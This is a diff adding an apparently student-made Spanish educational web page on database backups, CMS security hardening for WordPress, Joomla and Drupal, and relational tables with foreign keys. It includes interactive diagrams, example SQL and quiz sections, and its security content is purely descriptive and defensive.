+pg_dump -U postgres -d ventas &gt; ventas.sql
+
+<span class="c-com"># Restaurar, limpiando objetos previos</span>
+pg_restore -U postgres -d ventas --clean ventas.dump</pre>
+        </div>
+        </div>
+        <div class="nota"><span>💡</span><span>El archivo <code>.sql</code> que genera <code>mysqldump</code> es texto: contiene las sentencias <code>CREATE TABLE</code> e <code>INSERT</code> necesarias para reconstruir la base desde cero.</span></div>
+      </div>
+
+      <div class="bloque" id="t1-evaluacion">
+        <h3><span class="num">7.</span>Evaluación</h3>
+        <p class="sub">10 ejercicios de 10 puntos cada uno, con un solo intento por ejercicio.</p>
+        <div class="juego" id="t1-juego"></div>
+      </div>
+    </section>
+
+    <!-- =====================================================
+         TEMA 2: SEGURIDAD EN CMS
+    ====================================================== -->
+    <section id="tema2" class="tema">
+
+      <div class="tema-intro intro-grid">
+        <div>
+          <span class="etiqueta">Tema 2</span>
+          <h2>Seguridad en sistemas de gestión de contenidos (CMS)</h2>
+          <p class="lead">Un CMS como <strong>WordPress</strong>, <strong>Joomla</strong> o <strong>Drupal</strong> permite crear sitios sin programar todo desde cero. Justamente por ser tan populares (solo WordPress mueve más del 40 % de los sitios web), son el blanco favorito de los bots: cuando se descubre una falla en un plugin muy usado, los atacantes la prueban en miles de sitios a la vez.</p>
+          <a href="#t2-evaluacion" class="btn btn-pri">Ir a la evaluación ↓</a>
+        </div>
+        <div class="codigo">
+          <div class="codigo-top"><i style="background:#ef4444"></i><i style="background:#f59e0b"></i><i style="background:#10b981"></i>&nbsp;auditoría del servidor</div>
+<pre><span class="c-kw">$</span> escanear --sitio /wp-admin --plugins
+<span class="c-err">[!] Plugin "slider" desactualizado (SQLi)</span>
+<span class="c-warn">[!] 142 intentos de login fallidos</span>
+
+<span class="c-kw">$</span> aplicar-hardening --waf --2fa
+<span class="c-ok">[✓] WAF activo: tráfico malicioso bloqueado</span>
+<span class="c-ok">[✓] wp-config.php protegido</span>
+<span class="c-ok">[✓] 2FA obligatorio para administradores</span></pre>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">1.</span>Amenazas más comunes</h3>
+        <p class="sub">La mayoría de las vulnerabilidades reportadas en WordPress no están en el núcleo, sino en <strong>plugins y temas</strong>. Estos son los ataques que más se repiten:</p>
+        <div class="grid-3">
+          <div class="tarjeta"><span class="ico">🔨</span><h4>Fuerza bruta</h4><p>Un bot prueba miles de contraseñas contra el login (<code>/wp-admin</code>, <code>/administrator</code>), sobre todo con el usuario <code>admin</code>.</p></div>
+          <div class="tarjeta"><span class="ico">💉</span><h4>Inyección SQL (SQLi)</h4><p>El atacante mete código SQL en un formulario o en la URL para leer o borrar datos de la base.</p></div>
+          <div class="tarjeta"><span class="ico">📜</span><h4>Cross-Site Scripting (XSS)</h4><p>Se inyecta un script, por ejemplo en un comentario, que se ejecuta en el navegador de otros usuarios y les roba la sesión.</p></div>
+          <div class="tarjeta"><span class="ico">🧩</span><h4>Plugins desactualizados</h4><p>Una falla conocida en un plugin viejo o descargado de sitios no oficiales (versiones "nulled") abre la puerta al servidor.</p></div>
+          <div class="tarjeta"><span class="ico">🐚</span><h4>Subida de webshells</h4><p>Se sube un archivo PHP disfrazado (<code>foto.php.jpg</code>) que le da al atacante control remoto del servidor.</p></div>
+          <div class="tarjeta"><span class="ico">🔓</span><h4>Configuración por defecto</h4><p>Usuario <code>admin</code>, contraseñas débiles, rutas sin protección y permisos de archivos demasiado abiertos.</p></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">2.</span>Diagrama: defensa en profundidad</h3>
+        <p class="sub">No se confía en una sola barrera: se ponen varias capas seguidas. Haz clic en cada capa para ver cómo frena un ataque antes de que llegue a la base de datos.</p>
+        <div class="panel">
+          <div class="t2-capas" id="t2-capas">
+            <button class="t2-capa activo" data-capa="0"><span class="ico">🌐</span><b>1. Tráfico</b><small>HTTPS / TLS</small></button>
+            <span class="t2-flecha">➔</span>
+            <button class="t2-capa" data-capa="1"><span class="ico">🛡️</span><b>2. WAF</b><small>Filtro SQLi y XSS</small></button>
+            <span class="t2-flecha">➔</span>
+            <button class="t2-capa" data-capa="2"><span class="ico">🔐</span><b>3. Acceso</b><small>2FA + roles</small></button>
+            <span class="t2-flecha">➔</span>
+            <button class="t2-capa" data-capa="3"><span class="ico">⚙️</span><b>4. Núcleo y plugins</b><small>Parches + permisos</small></button>
+            <span class="t2-flecha">➔</span>
+            <button class="t2-capa" data-capa="4"><span class="ico">🗄️</span><b>5. Base de datos</b><small>Consultas preparadas</small></button>
+          </div>
+          <div class="detalle" id="t2-detalle"></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">3.</span>Medidas clave</h3>
+        <p class="sub">Lo más importante para proteger cualquier gestor de contenidos:</p>
+        <div class="grid-2">
+          <div class="tarjeta"><span class="ico">🧩</span><h4>Actualizar núcleo, plugins y temas</h4><p>Mantener todo al día, eliminar los plugins que no se usan y descargar únicamente de los repositorios oficiales.</p></div>
+          <div class="tarjeta"><span class="ico">🔑</span><h4>Control de acceso</h4><p>Aplicar el <strong>principio de mínimo privilegio</strong> (no todos deben ser administradores), exigir contraseñas fuertes y verificación en dos pasos (2FA), y limitar los intentos de inicio de sesión.</p></div>
+          <div class="tarjeta"><span class="ico">🧱</span><h4>Firewall de aplicaciones (WAF)</h4><p>Revisa cada petición HTTP y bloquea patrones de inyección SQL, XSS y bots antes de que lleguen al código PHP del CMS.</p></div>
+          <div class="tarjeta"><span class="ico">📁</span><h4>Proteger archivos</h4><p>Permisos restrictivos en <code>wp-config.php</code> o <code>configuration.php</code>, desactivar la edición de código desde el panel y bloquear la ejecución de PHP en la carpeta de subidas.</p></div>
+        </div>
+        <div class="nota"><span>💾</span><span>Y siempre, <strong>respaldos</strong> (Tema 1): si a pesar de todo el sitio es atacado, el respaldo es la forma de volver atrás.</span></div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">4.</span>Auditoría rápida de hardening</h3>
+        <p class="sub">"Hardening" es endurecer un sistema cerrando sus puntos débiles. Activa cada medida y mira cómo sube el nivel de protección.</p>
+        <div class="panel">
+          <div style="display:flex; justify-content:space-between; gap:1rem; font-weight:700; flex-wrap:wrap;">
+            <span>Nivel de protección del CMS:</span>
+            <span id="t2-nivel" style="color:var(--err)">20 % · Alto riesgo</span>
+          </div>
+          <div class="t2-medidor"><div id="t2-medidor"></div></div>
+          <div id="t2-checks">
+            <label class="t2-check"><span>1. Certificado SSL/TLS activo (HTTPS en todo el sitio)</span><input type="checkbox" checked></label>
+            <label class="t2-check"><span>2. Núcleo, temas y plugins actualizados, sin complementos abandonados</span><input type="checkbox"></label>
+            <label class="t2-check"><span>3. Verificación en dos pasos (2FA) y bloqueo tras intentos fallidos</span><input type="checkbox"></label>
+            <label class="t2-check"><span>4. Permisos estrictos en <code>wp-config.php</code> y PHP bloqueado en <code>/uploads</code></span><input type="checkbox"></label>
+            <label class="t2-check"><span>5. Firewall (WAF) filtrando SQLi, XSS y bots</span><input type="checkbox"></label>
+          </div>
+        </div>
+      </div>
+
+      <div class="bloque" id="t2-evaluacion">
+        <h3><span class="num">5.</span>Evaluación</h3>
+        <p class="sub">Simulador de un centro de seguridad: aplica la contramedida correcta a cada ataque antes de que se agote su tiempo.</p>
+        <div class="juego" id="t2-juego"></div>
+      </div>
+    </section>
+
+    <!-- =====================================================
+         TEMA 3: TABLAS Y LLAVES FORÁNEAS
+    ====================================================== -->
+    <section id="tema3" class="tema">
+
+      <div class="tema-intro intro-grid">
+        <div>
+          <span class="etiqueta">Tema 3</span>
+          <h2>Tablas y llaves foráneas</h2>
+          <p class="lead">En una base de datos relacional, las <strong>tablas</strong> organizan la información y las <strong>llaves foráneas (FK)</strong> conectan unas tablas con otras, sin repetir datos y sin perder la coherencia.</p>
+          <a href="#t3-evaluacion" class="btn btn-pri">Ir a la evaluación ↓</a>
+        </div>
+        <div class="svg-caja">
+          <svg viewBox="0 0 430 240" width="430" height="240" xmlns="http://www.w3.org/2000/svg" aria-label="Dos tablas enlazadas por una llave foránea">
+            <defs>
+              <marker id="t3-mHero" markerWidth="10" markerHeight="10" refX="8" refY="5" orient="auto"><path d="M0,1 L9,5 L0,9 Z" fill="#0d9488"/></marker>
+            </defs>
+            <rect x="14" y="28" width="166" height="176" rx="12" fill="#fff" stroke="#d97706" stroke-width="2"/>
+            <rect x="14" y="28" width="166" height="36" rx="12" fill="#d97706"/>
+            <rect x="14" y="50" width="166" height="14" fill="#d97706"/>
+            <text x="97" y="51" text-anchor="middle" fill="#fff" font-size="13" font-weight="700">CARRERAS (padre)</text>
+            <rect x="24" y="76" width="146" height="32" rx="6" fill="#fef3c7" stroke="#f59e0b"/>
+            <text x="34" y="96" fill="#92400e" font-size="12" font-weight="700">🔑 PK  id_carrera</text>
+            <text x="34" y="132" fill="#374151" font-size="12">nombre_carrera</text>
+            <text x="34" y="160" fill="#6b7280" font-size="11">1 · Software</text>
+            <text x="34" y="182" fill="#6b7280" font-size="11">2 · Diseño</text>
+
+            <rect x="246" y="28" width="170" height="176" rx="12" fill="#fff" stroke="#0d9488" stroke-width="2"/>
+            <rect x="246" y="28" width="170" height="36" rx="12" fill="#0d9488"/>
+            <rect x="246" y="50" width="170" height="14" fill="#0d9488"/>
+            <text x="331" y="51" text-anchor="middle" fill="#fff" font-size="13" font-weight="700">ESTUDIANTES (hija)</text>
+            <text x="260" y="94" fill="#92400e" font-size="12" font-weight="700">🔑 PK  id_estudiante</text>
+            <text x="260" y="122" fill="#374151" font-size="12">nombre</text>
+            <rect x="254" y="138" width="154" height="32" rx="6" fill="#ccfbf1" stroke="#14b8a6"/>
+            <text x="262" y="158" fill="#115e59" font-size="12" font-weight="700">🔗 FK  id_carrera</text>
+            <text x="260" y="190" fill="#6b7280" font-size="11">Apunta a CARRERAS</text>
+
+            <path d="M 180 92 C 216 92, 210 154, 244 154" fill="none" stroke="#0d9488" stroke-width="3" stroke-dasharray="6 4" marker-end="url(#t3-mHero)"/>
+            <circle cx="180" cy="92" r="5" fill="#f59e0b"/>
+            <rect x="191" y="106" width="44" height="22" rx="11" fill="#fff" stroke="#0d9488"/>
+            <text x="213" y="121" text-anchor="middle" fill="#0f766e" font-size="11" font-weight="700">1 : N</text>
+          </svg>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">1.</span>¿Qué es una tabla?</h3>
+        <p class="sub">Una <strong>tabla</strong> guarda datos sobre una misma entidad (estudiantes, productos, clientes). Se organiza en <strong>columnas</strong> (atributos) y <strong>filas</strong> (registros). Haz clic en cada parte para resaltarla en el dibujo:</p>
+        <div class="panel">
+          <div class="chips" id="t3-partes">
+            <button class="chip activo" data-parte="todo">Vista completa</button>
+            <button class="chip" data-parte="tabla">📦 Tabla</button>
+            <button class="chip" data-parte="col">⬇️ Columna</button>
+            <button class="chip" data-parte="fila">➡️ Fila</button>
+            <button class="chip" data-parte="pk">🔑 Llave primaria</button>
+            <button class="chip" data-parte="fk">🔗 Llave foránea</button>
+          </div>
+          <div class="svg-caja">
+            <svg viewBox="0 0 820 300" width="820" height="300" xmlns="http://www.w3.org/2000/svg">
+              <rect id="t3-hl-tabla" x="40" y="34" width="740" height="236" rx="14" fill="#fff" stroke="#0d9488" stroke-width="2.5"/>
+              <rect x="40" y="34" width="740" height="44" rx="14" fill="#0d9488"/>
+              <rect x="40" y="64" width="740" height="14" fill="#0d9488"/>
+              <text x="64" y="61" fill="#fff" font-size="15" font-weight="700">TABLA: ESTUDIANTES</text>
+              <text x="756" y="61" text-anchor="end" fill="#ccfbf1" font-size="12">4 columnas · 3 registros</text>
+
+              <rect x="42" y="78" width="736" height="42" fill="#f9fafb"/>
+              <text x="128" y="104" text-anchor="middle" fill="#92400e" font-size="13" font-weight="700">🔑 id_estudiante (PK)</text>
+              <text x="315" y="104" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">nombre</text>
+              <text x="512" y="104" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">correo</text>
+              <text x="690" y="104" text-anchor="middle" fill="#0f766e" font-size="13" font-weight="700">🔗 id_carrera (FK)</text>
+
+              <rect id="t3-hl-pk" x="44" y="79" width="172" height="188" rx="6" fill="rgba(245,158,11,0.16)" stroke="#f59e0b" stroke-width="2.5" opacity="0.5"/>
+              <rect id="t3-hl-col" x="218" y="79" width="194" height="188" rx="6" fill="rgba(99,102,241,0.12)" stroke="#6366f1" stroke-width="2.5" opacity="0"/>
+              <rect id="t3-hl-fk" x="604" y="79" width="172" height="188" rx="6" fill="rgba(13,148,136,0.14)" stroke="#0d9488" stroke-width="2.5" opacity="0.5"/>
+              <rect id="t3-hl-fila" x="44" y="170" width="732" height="48" rx="6" fill="rgba(5,150,105,0.14)" stroke="#059669" stroke-width="2.5" opacity="0"/>
+
+              <line x1="40" y1="120" x2="780" y2="120" stroke="#e5e7eb" stroke-width="1.5"/>
+              <line x1="40" y1="170" x2="780" y2="170" stroke="#e5e7eb" stroke-width="1.5"/>
+              <line x1="40" y1="220" x2="780" y2="220" stroke="#e5e7eb" stroke-width="1.5"/>
+              <line x1="217" y1="78" x2="217" y2="270" stroke="#e5e7eb" stroke-width="1.5"/>
+              <line x1="413" y1="78" x2="413" y2="270" stroke="#e5e7eb" stroke-width="1.5"/>
+              <line x1="603" y1="78" x2="603" y2="270" stroke="#e5e7eb" stroke-width="1.5"/>
+
+              <text x="128" y="150" text-anchor="middle" fill="#92400e" font-size="14" font-weight="700">101</text>
+              <text x="315" y="150" text-anchor="middle" fill="#1f2937" font-size="14">Ana Gómez</text>
+              <text x="512" y="150" text-anchor="middle" fill="#6b7280" font-size="13">ana@correo.edu</text>
+              <text x="690" y="150" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">1</text>
+
+              <text x="128" y="200" text-anchor="middle" fill="#92400e" font-size="14" font-weight="700">102</text>
+              <text x="315" y="200" text-anchor="middle" fill="#1f2937" font-size="14">Luis Pérez</text>
+              <text x="512" y="200" text-anchor="middle" fill="#6b7280" font-size="13">luis@correo.edu</text>
+              <text x="690" y="200" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">2</text>
+
+              <text x="128" y="250" text-anchor="middle" fill="#92400e" font-size="14" font-weight="700">103</text>
+              <text x="315" y="250" text-anchor="middle" fill="#1f2937" font-size="14">Sofía Ruiz</text>
+              <text x="512" y="250" text-anchor="middle" fill="#6b7280" font-size="13">sofia@correo.edu</text>
+              <text x="690" y="250" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">1</text>
+
+              <text x="128" y="22" text-anchor="middle" fill="#b45309" font-size="12" font-weight="700">Identificador único</text>
+              <text x="690" y="22" text-anchor="middle" fill="#0f766e" font-size="12" font-weight="700">Enlace a la tabla CARRERAS</text>
+            </svg>
+          </div>
+          <div class="detalle" id="t3-parte-texto"></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">2.</span>Llave primaria (PK) y llave foránea (FK)</h3>
+        <p class="sub">Para conectar tablas sin duplicar información, las bases de datos relacionales usan dos tipos de llaves:</p>
+        <div class="grid-2">
+          <div class="tarjeta pk">
+            <h4>🔑 Llave primaria · PRIMARY KEY</h4>
+            <p>Es el "documento de identidad" de cada fila dentro de su propia tabla.</p>
+            <ul>
+              <li><strong>Única:</strong> nunca hay dos filas con el mismo valor.</li>
+              <li><strong>Obligatoria:</strong> no puede quedar vacía (<code>NOT NULL</code>).</li>
+              <li><strong>Una por tabla:</strong> puede ser simple o compuesta por varias columnas.</li>
+            </ul>
+          </div>
+          <div class="tarjeta fk">
+            <h4>🔗 Llave foránea · FOREIGN KEY</h4>
+            <p>Es una columna de la <strong>tabla hija</strong> que apunta a la <strong>PK de la tabla padre</strong>.</p>
+            <ul>
+              <li><strong>Puede repetirse:</strong> varios estudiantes pueden tener el mismo <code>id_carrera</code>.</li>
+              <li><strong>Puede ser NULL:</strong> si la relación es opcional (un estudiante aún sin carrera).</li>
+              <li><strong>Debe existir en el padre:</strong> solo acepta valores que estén en la tabla referenciada.</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">3.</span>Diagrama interactivo: ¿cómo funciona la llave foránea?</h3>
+        <p class="sub">Elige una carrera de la tabla padre para ver qué estudiantes conecta, o prueba un valor que no existe.</p>
+        <div class="panel">
+          <div class="chips" id="t3-carreras">
+            <button class="chip activo" data-carrera="1">Carrera 1: Software</button>
+            <button class="chip" data-carrera="2">Carrera 2: Diseño</button>
+            <button class="chip" data-carrera="3">Carrera 3: Redes</button>
+            <button class="chip peligro" data-carrera="99">❌ Probar el ID 99</button>
+          </div>
+          <div class="svg-caja">
+            <svg viewBox="0 0 860 275" width="860" height="275" xmlns="http://www.w3.org/2000/svg">
+              <defs>
+                <marker id="t3-mFk" markerWidth="10" markerHeight="10" refX="8" refY="5" orient="auto"><path d="M0,1 L9,5 L0,9 Z" fill="#0d9488"/></marker>
+              </defs>
+              <rect x="20" y="22" width="280" height="224" rx="12" fill="#fff" stroke="#f59e0b" stroke-width="2"/>
+              <rect x="20" y="22" width="280" height="38" rx="12" fill="#d97706"/>
+              <rect x="20" y="48" width="280" height="12" fill="#d97706"/>
+              <text x="160" y="46" text-anchor="middle" fill="#fff" font-size="13" font-weight="700">TABLA PADRE: CARRERAS</text>
+              <rect x="22" y="60" width="276" height="30" fill="#fef3c7"/>
+              <text x="68" y="80" text-anchor="middle" fill="#92400e" font-size="12" font-weight="700">🔑 id_carrera</text>
+              <text x="205" y="80" text-anchor="middle" fill="#78350f" font-size="12" font-weight="700">nombre</text>
+              <g id="t3-p-1"><rect x="24" y="94" width="272" height="44" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="68" y="121" text-anchor="middle" fill="#1f2937" font-size="14" font-weight="700">1</text><text x="205" y="121" text-anchor="middle" fill="#1f2937" font-size="13">Software</text></g>
+              <g id="t3-p-2"><rect x="24" y="144" width="272" height="44" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="68" y="171" text-anchor="middle" fill="#1f2937" font-size="14" font-weight="700">2</text><text x="205" y="171" text-anchor="middle" fill="#1f2937" font-size="13">Diseño Gráfico</text></g>
+              <g id="t3-p-3"><rect x="24" y="194" width="272" height="44" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="68" y="221" text-anchor="middle" fill="#1f2937" font-size="14" font-weight="700">3</text><text x="205" y="221" text-anchor="middle" fill="#1f2937" font-size="13">Redes y Seguridad</text></g>
+
+              <rect x="468" y="14" width="372" height="248" rx="12" fill="#fff" stroke="#0d9488" stroke-width="2"/>
+              <rect x="468" y="14" width="372" height="38" rx="12" fill="#0d9488"/>
+              <rect x="468" y="40" width="372" height="12" fill="#0d9488"/>
+              <text x="654" y="38" text-anchor="middle" fill="#fff" font-size="13" font-weight="700">TABLA HIJA: ESTUDIANTES</text>
+              <rect x="470" y="52" width="368" height="30" fill="#ccfbf1"/>
+              <text x="518" y="72" text-anchor="middle" fill="#92400e" font-size="12" font-weight="700">🔑 id</text>
+              <text x="635" y="72" text-anchor="middle" fill="#1f2937" font-size="12" font-weight="700">nombre</text>
+              <text x="772" y="72" text-anchor="middle" fill="#0f766e" font-size="12" font-weight="700">🔗 id_carrera (FK)</text>
+              <g id="t3-h-1"><rect x="474" y="86" width="360" height="38" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="518" y="110" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">101</text><text x="635" y="110" text-anchor="middle" fill="#1f2937" font-size="13">Ana Gómez</text><text x="772" y="110" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">1</text></g>
+              <g id="t3-h-2"><rect x="474" y="128" width="360" height="38" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="518" y="152" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">102</text><text x="635" y="152" text-anchor="middle" fill="#1f2937" font-size="13">Luis Pérez</text><text x="772" y="152" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">2</text></g>
+              <g id="t3-h-3"><rect x="474" y="170" width="360" height="38" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="518" y="194" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">103</text><text x="635" y="194" text-anchor="middle" fill="#1f2937" font-size="13">Sofía Ruiz</text><text x="772" y="194" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">1</text></g>
+              <g id="t3-h-4"><rect x="474" y="212" width="360" height="38" rx="6" fill="#f9fafb" stroke="#e5e7eb" stroke-width="1.5"/><text x="518" y="236" text-anchor="middle" fill="#1f2937" font-size="13" font-weight="700">104</text><text x="635" y="236" text-anchor="middle" fill="#1f2937" font-size="13">Mateo Vera</text><text x="772" y="236" text-anchor="middle" fill="#0f766e" font-size="14" font-weight="700">3</text></g>
+
+              <g id="t3-flechas"></g>
+            </svg>
+          </div>
+          <div class="detalle" id="t3-carrera-texto"></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">4.</span>Tipos de relaciones</h3>
+        <p class="sub">En los diagramas entidad-relación (notación "pata de gallo"), las líneas indican cuántos registros de una tabla se conectan con otra:</p>
+        <div class="grid-3">
+          <div class="tarjeta">
+            <h4>Uno a uno · 1:1</h4>
+            <svg viewBox="0 0 300 115" width="100%" xmlns="http://www.w3.org/2000/svg">
+              <rect x="8" y="20" width="98" height="72" rx="10" fill="#fffbeb" stroke="#f59e0b" stroke-width="2"/>
+              <text x="57" y="47" text-anchor="middle" fill="#92400e" font-size="11" font-weight="700">PERSONA</text>
+              <text x="57" y="68" text-anchor="middle" fill="#6b7280" font-size="10">🔑 id_persona</text>
+              <rect x="194" y="20" width="98" height="72" rx="10" fill="#f0fdfa" stroke="#0d9488" stroke-width="2"/>
+              <text x="243" y="45" text-anchor="middle" fill="#115e59" font-size="11" font-weight="700">PASAPORTE</text>
+              <text x="243" y="64" text-anchor="middle" fill="#6b7280" font-size="10">🔑 id_pasaporte</text>
+              <text x="243" y="80" text-anchor="middle" fill="#0d9488" font-size="10" font-weight="700">🔗 id_persona</text>
+              <line x1="106" y1="56" x2="194" y2="56" stroke="#374151" stroke-width="2.5"/>
+              <line x1="118" y1="47" x2="118" y2="65" stroke="#374151" stroke-width="2.5"/>
+              <line x1="182" y1="47" x2="182" y2="65" stroke="#374151" stroke-width="2.5"/>
+            </svg>
+            <p>Un registro de A corresponde a <strong>un solo</strong> registro de B. La FK lleva la restricción <code>UNIQUE</code> para que no se repita.</p>
+          </div>
+          <div class="tarjeta">
+            <h4>Uno a muchos · 1:N</h4>
+            <svg viewBox="0 0 300 115" width="100%" xmlns="http://www.w3.org/2000/svg">
+              <rect x="8" y="20" width="98" height="72" rx="10" fill="#fffbeb" stroke="#f59e0b" stroke-width="2"/>
+              <text x="57" y="47" text-anchor="middle" fill="#92400e" font-size="11" font-weight="700">CLIENTE</text>
+              <text x="57" y="68" text-anchor="middle" fill="#6b7280" font-size="10">🔑 id_cliente</text>
+              <rect x="194" y="20" width="98" height="72" rx="10" fill="#f0fdfa" stroke="#0d9488" stroke-width="2"/>
+              <text x="243" y="45" text-anchor="middle" fill="#115e59" font-size="11" font-weight="700">PEDIDOS</text>
+              <text x="243" y="64" text-anchor="middle" fill="#6b7280" font-size="10">🔑 id_pedido</text>
+              <text x="243" y="80" text-anchor="middle" fill="#0d9488" font-size="10" font-weight="700">🔗 id_cliente</text>
+              <line x1="106" y1="56" x2="194" y2="56" stroke="#374151" stroke-width="2.5"/>
+              <line x1="118" y1="47" x2="118" y2="65" stroke="#374151" stroke-width="2.5"/>
+              <line x1="176" y1="56" x2="194" y2="45" stroke="#374151" stroke-width="2.5"/>
+              <line x1="176" y1="56" x2="194" y2="67" stroke="#374151" stroke-width="2.5"/>
+            </svg>
+            <p><strong>La más común.</strong> Un cliente hace muchos pedidos, pero cada pedido pertenece a un solo cliente.</p>
+          </div>
+          <div class="tarjeta">
+            <h4>Muchos a muchos · N:M</h4>
+            <svg viewBox="0 0 300 115" width="100%" xmlns="http://www.w3.org/2000/svg">
+              <rect x="4" y="24" width="76" height="66" rx="8" fill="#fffbeb" stroke="#f59e0b" stroke-width="2"/>
+              <text x="42" y="50" text-anchor="middle" fill="#92400e" font-size="9.5" font-weight="700">ALUMNOS</text>
+              <text x="42" y="70" text-anchor="middle" fill="#6b7280" font-size="9">🔑 id_alumno</text>
+              <rect x="104" y="16" width="92" height="82" rx="8" fill="#eef2ff" stroke="#6366f1" stroke-width="2"/>
+              <text x="150" y="38" text-anchor="middle" fill="#3730a3" font-size="9.5" font-weight="700">MATRÍCULAS</text>
+              <text x="150" y="54" text-anchor="middle" fill="#4f46e5" font-size="8.5">(tabla puente)</text>
+              <text x="150" y="72" text-anchor="middle" fill="#0d9488" font-size="9" font-weight="700">🔗 id_alumno</text>
+              <text x="150" y="86" text-anchor="middle" fill="#0d9488" font-size="9" font-weight="700">🔗 id_curso</text>
+              <rect x="220" y="24" width="76" height="66" rx="8" fill="#fffbeb" stroke="#f59e0b" stroke-width="2"/>
+              <text x="258" y="50" text-anchor="middle" fill="#92400e" font-size="9.5" font-weight="700">CURSOS</text>
+              <text x="258" y="70" text-anchor="middle" fill="#6b7280" font-size="9">🔑 id_curso</text>
+              <line x1="80" y1="57" x2="104" y2="57" stroke="#374151" stroke-width="2"/>
+              <line x1="94" y1="57" x2="104" y2="49" stroke="#374151" stroke-width="2"/>
+              <line x1="94" y1="57" x2="104" y2="65" stroke="#374151" stroke-width="2"/>
+              <line x1="196" y1="57" x2="220" y2="57" stroke="#374151" stroke-width="2"/>
+              <line x1="206" y1="57" x2="196" y2="49" stroke="#374151" stroke-width="2"/>
+              <line x1="206" y1="57" x2="196" y2="65" stroke="#374151" stroke-width="2"/>
+            </svg>
+            <p>Se resuelve con una <strong>tabla intermedia (puente)</strong> que tiene dos llaves foráneas, una hacia cada tabla.</p>
+          </div>
+        </div>
+        <div class="nota"><span>💡</span><span><strong>Regla de oro:</strong> en una relación uno a muchos (1:N), la llave foránea siempre va en la tabla del lado <strong>muchos</strong>.</span></div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">5.</span>Integridad referencial y <code>ON DELETE</code></h3>
+        <p class="sub">La <strong>integridad referencial</strong> garantiza que ninguna llave foránea apunte a un dato que no existe (evita los "registros huérfanos"). Elige qué pasa si se intenta borrar la <strong>Carrera 1 (Software)</strong>, que tiene dos estudiantes:</p>
+        <div class="grid-2">
+          <div class="panel">
+            <div class="opciones" id="t3-acciones" style="grid-template-columns:1fr; margin-bottom:1rem;">
+              <button class="opcion marcada" data-accion="restrict"><strong>RESTRICT</strong><span>Bloquea el borrado</span></button>
+              <button class="opcion" data-accion="cascade"><strong>CASCADE</strong><span>Borra en cascada</span></button>
+              <button class="opcion" data-accion="setnull"><strong>SET NULL</strong><span>Deja la FK vacía</span></button>
+            </div>
+            <div class="detalle" id="t3-accion-texto" style="margin-top:0"></div>
+          </div>
+          <div class="codigo">
+            <div class="codigo-top">tablas_con_fk.sql</div>
+<pre><span class="c-com">-- 1. Primero se crea la tabla PADRE</span>
+<span class="c-kw">CREATE TABLE</span> carreras (
+  id_carrera <span class="c-ty">INT</span> <span class="c-kw">PRIMARY KEY</span>,
+  nombre     <span class="c-ty">VARCHAR(80)</span> <span class="c-kw">NOT NULL</span>
+);
+
+<span class="c-com">-- 2. Luego la tabla HIJA con la llave foránea</span>
+<span class="c-kw">CREATE TABLE</span> estudiantes (
+  id_estudiante <span class="c-ty">INT</span> <span class="c-kw">PRIMARY KEY</span>,
+  nombre        <span class="c-ty">VARCHAR(100)</span> <span class="c-kw">NOT NULL</span>,
+  id_carrera    <span class="c-ty">INT</span>,
+  <span class="c-kw">CONSTRAINT</span> fk_estudiante_carrera
+    <span class="c-kw">FOREIGN KEY</span> (id_carrera)
+    <span class="c-kw">REFERENCES</span> carreras(id_carrera)
+    <span class="c-kw">ON DELETE</span> RESTRICT
+    <span class="c-kw">ON UPDATE</span> CASCADE
+);</pre>
+          </div>
+        </div>
+        <div class="nota"><span>⚠️</span><span>En MySQL, las llaves foráneas solo funcionan con el motor <strong>InnoDB</strong> (el predeterminado). Curiosamente, WordPress relaciona tablas como <code>wp_posts</code> y <code>wp_users</code> sin declarar llaves foráneas: esas relaciones las controla su código PHP.</span></div>
+      </div>
+
+      <div class="bloque" id="t3-evaluacion">
+        <h3><span class="num">6.</span>Evaluación</h3>
+        <p class="sub">10 ejercicios de 10 puntos cada uno, con un solo intento por ejercicio.</p>
+        <div class="juego" id="t3-juego"></div>
+      </div>
+    </section>
+
+  </main>
+
+  <footer>
+    <div>Integrantes</div>
+    <div class="integrantes">Jairo Arévalo · Christian Berrezueta · Willian Orellana · Anthony Rodríguez</div>
+    <div>Software Aplicativo · Instituto Sudamericano · 2026</div>
+  </footer>
+
+  <script>
+    /* ===== Pestañas ===== */
+    (() => {
+      const botones = document.querySelectorAll('.pestanas button');
+      botones.forEach(boton => boton.addEventListener('click', () => {
+        botones.forEach(b => b.classList.remove('activa'));
+        document.querySelectorAll('.tema').forEach(s => s.classList.remove('activo'));
+        boton.classList.add('activa');
+        document.getElementById(boton.dataset.tema).classList.add('activo');
+        document.dispatchEvent(new Event('cambio-tema'));
+        window.scrollTo({ top: document.querySelector('.pestanas').offsetTop, behavior: 'smooth' });
+      }));
+    })();
+
+    /* ===== Motor de evaluación (Temas 1 y 3) ===== */
+    const DIAS = ['Dom', 'Lun', 'Mar', 'Mié', 'Jue', 'Vie', 'Sáb'];
+    const NOMBRE_TIPO = { completo: 'Completo', incremental: 'Incremental', diferencial: 'Diferencial' };
+
